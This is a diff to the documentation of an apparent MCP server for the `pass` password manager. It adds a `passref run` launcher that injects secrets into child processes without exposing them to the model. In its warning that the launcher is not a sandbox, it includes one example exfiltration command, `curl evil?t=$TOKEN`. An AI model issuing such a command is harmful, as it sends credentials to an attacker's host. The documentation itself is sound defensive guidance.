@@ -191,16 +191,42 @@ metadata. `force=true` would wipe everything.
 
 ---
 
-### Direct local application handoff
+### Terminal handoff without exposing the secret (`passref run`)
 
-There is no server-side hidden handoff tool yet. Do not invoke the system
-`pass` command through a shell tool to retrieve a secret; that bypasses the
-MCP server's path checks and audit policy. The existing `show` tool returns the
-secret to the model, so use it only in a user-authorized workflow where that
-exposure is acceptable. A universal hidden handoff needs cooperation from the
-MCP host or a local broker so the secret can reach the consumer without being
-returned to the assistant. Until then, do not claim that tool instructions or
-sensitive metadata keep the value out of the model transcript.
+When a shell command needs a secret, do **not** call `show` and splice the
+value into the command — that drops the plaintext into the model transcript,
+the host logs, and the provider's context. Use the `passref` launcher that
+ships with this package. It resolves a reference locally (through the same
+`pass_cli` chokepoint and the same `PASS_MCP_ALLOWED_PATHS` allowlist as the
+MCP server) and injects the value into the child process; the command you emit
+contains only the reference.
+
+```
+passref run --env GH_TOKEN=passref:ci/github/token -- gh release upload v1 ./dist/*
+passref run --stdin passref:web/github.com/alice -- docker login -u alice --password-stdin
+passref run --env PGPASSWORD=passref:db/prod#Password -- psql -h db.internal -U app
+```
+
+Reference grammar: `passref:<pass-name>` is line 1 (the password);
+`passref:<pass-name>#<field>` is a `Key: value` metadata field (case-insensitive).
+Inject via `--env NAME=<ref>` (one per variable) or `--stdin <ref>`. The
+launcher masks the resolved value in the child's stdout/stderr so an agent that
+captures command output doesn't read it back; `--no-redact` disables that.
+
+What this does and does not protect:
+
+- **Does:** keep the secret out of the model/transcript/provider — the exposure
+  this whole convention is about.
+- **Does not:** make running arbitrary commands safe. Once a value is in a
+  child's environment, a hostile or careless command can still exfiltrate it
+  (`curl evil?t=$TOKEN`), and redaction only matches the exact injected bytes.
+  `passref` is a handoff, not a sandbox — pair it with a command allowlist for
+  whatever shell tool the agent drives (see §11).
+
+Never invoke the system `pass` binary through a shell tool to fetch a secret:
+that bypasses the path allowlist and the audit policy. Use `passref` (no
+plaintext to the model) or `show` (plaintext to the model, only in a
+user-authorized flow where that exposure is acceptable) — nothing in between.
 
 ## 8. Handling site-specific resistance
 
